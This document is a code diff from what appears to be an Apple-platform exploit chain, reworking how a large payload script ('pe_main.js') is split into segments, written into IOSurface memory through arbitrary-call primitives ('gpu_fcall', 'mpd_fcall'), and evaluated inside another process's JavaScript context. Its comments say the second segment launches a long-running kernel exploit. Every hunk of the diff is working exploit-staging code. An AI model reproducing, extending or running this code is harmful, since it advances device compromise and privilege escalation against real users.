@@ -8050,7 +8050,7 @@
     // Convert pe_main.js to UTF-8 using TextEncoder, write bytes directly to IOSurface
     let full_code = getJS('pe_main.js').replace(/[^\x00-\x7f]/g, function(c) { if (c === '—') return '--'; return '?'; });
     LOG(`[MPD] pe_main.js raw size: ${full_code.length} chars`);
-    // Strip IIFE wrapper to enable JSC lazy compilation (function declarations → top-level)
+    // Strip IIFE wrapper and /******/ comments for segmented eval
     function strip_iife(code) {
       let s = code;
       if (s.startsWith('(() => {\n')) { s = s.substring(9); }
@@ -8059,34 +8059,34 @@
     }
     full_code = strip_iife(full_code);
     LOG(`[MPD] pe_main.js after IIFE strip: ${full_code.length} chars`);
+    full_code = full_code.split('/******/').join('');
+    LOG(`[MPD] pe_main.js after /******/ removal: ${full_code.length} chars`);
 
-    // Fix: remove all /******/ comment prefixes
-    full_code = full_code.replace(/\/\*\*\*\*\*\//g, '');
-    LOG(`[MPD] pe_main.js after fix: ${full_code.length} chars`);
-
-    // --- Segmented evaluateScript approach ---
-    // After stripping IIFE, JSC lazy-compiles function declarations → fast parse
-    // Loading order: modules FIRST (synchronous), then pe_main (nowait+poll), then entry (sync)
-    function split_module_segments(code, maxBytes) {
-      let lines = code.split('\n');
-      let segs = [];
-      let cur = '';
-      let curBytes = 0;
-      for (let i = 0; i < lines.length; i++) {
-        let line = lines[i];
-        let lineBytes = line.length + 1;
-        let isModuleBoundary = line.includes('globalThis.__webpack_modules__[');
-        if (curBytes + lineBytes > maxBytes && curBytes > 0 && isModuleBoundary) {
-          segs.push(cur);
-          cur = '';
-          curBytes = 0;
-        }
-        cur += line + '\n';
-        curBytes += lineBytes;
+    // --- Segmented evaluateScript ---
+    // Split at __webpack_modules__ object closing: '});' before 'var __webpack_module_cache__'
+    // Segment 1: header + webpack IIFE + all module definitions (265KB)
+    // Segment 2: webpack runtime + entry point + try-catch + exit (494KB)
+    // Both segments execute in same JSContext → variables accumulate
+    let anchor = full_code.indexOf('var __webpack_module_cache__');
+    let seg1, seg2;
+    if (anchor !== -1) {
+      // Search backwards for the '});' that closes the modules object
+      let searchChunk = full_code.substring(Math.max(0, anchor - 200), anchor);
+      let lastClose = searchChunk.lastIndexOf('});');
+      if (lastClose !== -1) {
+        let splitAt = Math.max(0, anchor - 200) + lastClose + 3; // after '}); '
+        seg1 = full_code.substring(0, splitAt);
+        seg2 = full_code.substring(splitAt);
+        LOG(`[MPD] Segmented eval: seg1=${seg1.length} chars (${(seg1.length/1024).toFixed(1)}KB), seg2=${seg2.length} chars (${(seg2.length/1024).toFixed(1)}KB)`);
+      } else {
+        LOG(`[MPD] WARNING: could not find '});' before module_cache`);
+        seg1 = full_code; seg2 = null;
       }
-      if (cur.length > 0) segs.push(cur);
-      return segs;
+    } else {
+      LOG(`[MPD] WARNING: could not find module_cache marker`);
+      seg1 = full_code; seg2 = null;
     }
+
     let CFSTRINGGETLENGTH = func_resolve("CFStringGetLength");
     function mpd_fcall_health_check() {
       let retval_ptr = surface_address + 0x428n; // final_fcall_buf_local + 0x28n
@@ -8148,43 +8148,47 @@
     let eval_base = 0x40000n;
     let chunk_size = 0x40000n;
 
-    // Step 1: Skip module loading — original pe_main.js has modules inline
-    LOG("[MPD] skipping module loading (original pe_main has inline modules)");
-
-    // Step 2: Evaluate pe_main (nowait + poll)
-    let te = new TextEncoder();
-
-    let code_bytes = te.encode(full_code);
-    LOG(`[MPD] pe_main UTF-8 encoded: ${code_bytes.length} bytes`);
-    let code_len = BigInt(code_bytes.length);
-    let code_offset = eval_base;
-    let write_offset = 0;
-    while (write_offset < code_bytes.length) {
-      let sz = BigInt(Math.min(code_bytes.length - write_offset, Number(chunk_size)));
-      for (let i = 0; i < Number(sz); i++) fast_scratchpad_u8[i] = code_bytes[write_offset + i];
-      gpu_fcall(MEMCPY, surface_address + code_offset + BigInt(write_offset), fast_scratchpad, sz);
-      write_offset += Number(sz);
+    // Segment 1: header + webpack IIFE (modules + runtime) — synchronous eval
+    LOG(`[MPD] Evaluating segment 1 (${seg1.length} chars)...`);
+    let seg1_ok = eval_code_on_mpd(seg1, 'pe_main_seg1', eval_base);
+    if (!seg1_ok) {
+      LOG("[MPD] SEG-EVAL: segment 1 FAILED, aborting");
+    } else {
+      LOG("[MPD] SEG-EVAL: segment 1 OK");
     }
-    uwrite8(surface_address + code_offset + code_len, 0n);
-    LOG(`[MPD] pe_main written to IOSurface at 0x${code_offset.toString(16)} (${code_len} bytes)`);
 
-    let code_remote_addr = surface_address_remote + code_offset;
-    let pe_main_cfstr = mpd_fcall(CFSTRINGCREATEWITHBYTES, kCFAllocatorDefault, code_remote_addr, code_len, kCFStringEncodingUTF8, 0n);
-    LOG(`[MPD] pe_main CFString: ${pe_main_cfstr.hex()}`);
-    let cfstr_char_count = mpd_fcall(CFSTRINGGETLENGTH, pe_main_cfstr);
-    LOG(`[MPD] CFStringGetLength: ${cfstr_char_count} (expect ~${full_code.length})`);
+    // Segment 2: entry point + catch/finally + exit — nowait + poll (long-running exploit)
+    if (seg2 != null) {
+      LOG(`[MPD] Evaluating segment 2 (${seg2.length} chars, nowait + poll)...`);
+      // Write segment 2 to IOSurface
+      let te = new TextEncoder();
+      let code_bytes = te.encode(seg2);
+      let code_len = BigInt(code_bytes.length);
+      let code_offset = eval_base;
+      let write_offset = 0;
+      while (write_offset < code_bytes.length) {
+        let sz = BigInt(Math.min(code_bytes.length - write_offset, Number(chunk_size)));
+        for (let i = 0; i < Number(sz); i++) fast_scratchpad_u8[i] = code_bytes[write_offset + i];
+        gpu_fcall(MEMCPY, surface_address + code_offset + BigInt(write_offset), fast_scratchpad, sz);
+        write_offset += Number(sz);
+      }
+      uwrite8(surface_address + code_offset + code_len, 0n);
+      let code_remote_addr = surface_address_remote + code_offset;
+      let seg2_cfstr = mpd_fcall(CFSTRINGCREATEWITHBYTES, kCFAllocatorDefault, code_remote_addr, code_len, kCFStringEncodingUTF8, 0n);
+      let cfstr_len = mpd_fcall(CFSTRINGGETLENGTH, seg2_cfstr);
+      LOG(`[MPD] seg2 CFString: ${seg2_cfstr.hex()} len=${cfstr_len}`);
 
-    // Use nowait + poll: pe_main may take a long time to execute (kernel exploit)
-    LOG("[MPD] pe_main evaluateScript (nowait + poll)...");
-    mpd_evaluateScript_nowait(ctx, pe_main_cfstr);
+      // Use nowait for segment 2 (contains start() → kernel exploit → long-running)
+      mpd_evaluateScript_nowait(ctx, seg2_cfstr);
 
-    // Check for exception after a short delay
-    usleep(500000n); // 500ms
-    let exception_val = mpd_objectForKeyedSubscript(ctx, "exception");
-    LOG(`[MPD] pe_main exception check: ${exception_val.hex()}`);
-    if (exception_val != 0n) {
-      let exception_str = mpd_objectForKeyedSubscript(ctx, "exception.toString()");
-      LOG(`[MPD] pe_main exception: ${exception_str}`);
+      // Check for exception after a short delay
+      usleep(500000n); // 500ms
+      let exception_val = mpd_objectForKeyedSubscript(ctx, "exception");
+      LOG(`[MPD] seg2 exception check: ${exception_val.hex()}`);
+      if (exception_val != 0n) {
+        let exception_str = mpd_objectForKeyedSubscript(ctx, "exception.toString()");
+        LOG(`[MPD] seg2 exception: ${exception_str}`);
+      }
     }
 
     // Poll markers every 2s for up to 120s (read-only, no fcall interference)
@@ -8226,7 +8230,10 @@
       if (c === '—') return '--';
       return '?';
     });
-    let entry_stripped = strip_iife(entry_raw);
+    // Inline IIFE strip for entry (small file, safe to strip)
+    let entry_stripped = entry_raw;
+    if (entry_stripped.startsWith('(() => {\n')) { entry_stripped = entry_stripped.substring(9); }
+    entry_stripped = entry_stripped.replace(/\n\}\)\(\);\s*$/, '');
     LOG(`[MPD] SEG-EVAL: pe_main_entry.js ${entry_raw.length}→${entry_stripped.length} chars`);
     eval_code_on_mpd(entry_stripped, 'pe_main_entry', eval_base);
     // After entry, read final markers
